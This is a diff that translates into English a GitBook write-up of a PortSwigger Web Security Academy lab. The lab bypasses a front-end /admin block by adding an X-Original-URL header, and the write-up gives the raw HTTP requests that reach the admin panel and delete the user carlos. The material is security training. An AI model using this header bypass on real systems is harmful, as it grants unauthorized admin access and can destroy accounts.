@@ -1,28 +1,47 @@
 ---
+description: >-
+  URL Based Access Control Bypass notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: user-lock
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# URL Based Access Control Bypass
 
-# Contournement du contrôle d’accès basé sur l’URL
-
-### URL-based access control can be circumvented
+### URL-based Access Control Can Be Circumvented
 
 {% embed url="https://portswigger.net/web-security/access-control/lab-url-based-access-control-can-be-circumvented" %}
 
-Dans cet exercice, le site possède un panneau d’administration situé à **/admin**, officiellement bloqué par un filtre frontal qui empêche tout accès externe.\
-Cependant, l’application back-end utilise un framework qui reconnaît l’en-tête **X-Original-URL**, permettant ainsi de contourner la restriction.
+In this exercise, the site has an administration panel located at **/admin**, officially blocked by a frontal filter that prevents external access. \
+However, the back-end application uses a framework that recognizes the **X-Original-URL** header, thus bypassing the restriction.
 
 <figure><img src="../../.gitbook/assets/{A7EE16C1-9554-4C45-AF00-1074A5C6D75A}.png" alt=""><figcaption></figcaption></figure>
 
-#### **Analyse et exploitation**
+#### **Analysis and Exploitation**
 
-En tentant d’accéder directement à **/admin**, l’accès est refusé.\
-Pour contourner ce filtrado, il suffit d’intercepter une requête (par exemple vers la racine `/`) et d’y ajouter l’en-tête suivant :
+By attempting to access directly to **/admin**, access is denied. \
+To bypass this filter, simply intercept a query (e.g. to the `/` root) and add the following header:
 
 ```http
 X-Original-URL: /admin
 ```
 
-Exemple de requête modifiée :
+Example of modified request:
 
 ```http
 GET / HTTP/2
@@ -31,13 +50,13 @@ Cookie: session=zZPNq7xgRqmex89AnUMQRWEzngZl7ShX
 X-Original-Url: /admin
 ```
 
-Le serveur back-end interprète cet en-tête et renvoie **200 OK**, donnant accès au panneau d’administration.
+The back-end server interprets this header and returns **200 OK**, giving access to the admin panel.
 
 <figure><img src="../../.gitbook/assets/{8FE7CDD7-816E-47B7-9341-32307CEB2D1A}.png" alt=""><figcaption></figcaption></figure>
 
-#### **Suppression de l’utilisateur**
+#### **Deletion of the User**
 
-Pour supprimer l’utilisateur **carlos**, on forge une nouvelle requête en redirigeant l’URL interne grâce au même en-tête :
+To remove the user **carlos**, a new query is forged by redirecting the internal URL with the same header:
 
 ```http
 GET /?username=carlos HTTP/2
@@ -46,4 +65,4 @@ Cookie: session=zZPNq7xgRqmex89AnUMQRWEzngZl7ShX
 X-Original-Url: /admin/delete
 ```
 
-La suppression est alors effectuée avec succès.
+The deletion is then carried out successfully.
